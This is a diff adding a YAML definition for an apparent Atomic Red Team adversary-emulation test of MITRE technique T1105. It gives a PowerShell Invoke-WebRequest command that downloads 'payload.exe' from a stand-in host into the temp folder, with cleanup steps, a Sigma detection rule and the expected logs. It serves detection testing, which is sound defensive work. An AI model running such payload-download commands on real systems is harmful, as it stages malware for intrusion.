@@ -1,0 +1,26 @@
+id: T1105
+name: Ingress Tool Transfer (PowerShell IWR)
+tactic: command_and_control
+platform: windows
+risk_level: Low
+description: 'Atomic Red Team test: Ingress Tool Transfer (PowerShell IWR). MITRE ATT&CK T1105 - Command and Control.'
+mitre_attack:
+  tactic: Command and Control
+  tactic_id: TA0011
+  technique: Ingress Tool Transfer (PowerShell IWR)
+  subtechnique: null
+atomic_tests:
+- name: Ingress Tool Transfer (PowerShell IWR)
+  command: Invoke-WebRequest -Uri "https://raw.githubusercontent.test/payload.exe" -OutFile "$env:temp\payload_iwr.exe"
+  cleanup: del %temp%\payload_iwr.exe
+  elevation_required: false
+  supported_platforms:
+  - windows
+detection:
+  sigma_rule: "title: Ingress Tool Transfer (PowerShell IWR)\nlogsource:\n  category: process_creation\n  product: windows\ndetection:\n  selection:\n    Image|endswith: '\\powershell.exe'\n    CommandLine|contains:\
+    \ 'Invoke-WebRequest'\n  condition: selection\n"
+  expected_logs:
+  - source: Security
+    event_id: 4688
+    description: Process creation event for Ingress Tool Transfer (PowerShell IWR)
+demo_output: PowerShell IWR download initiated to temp directory
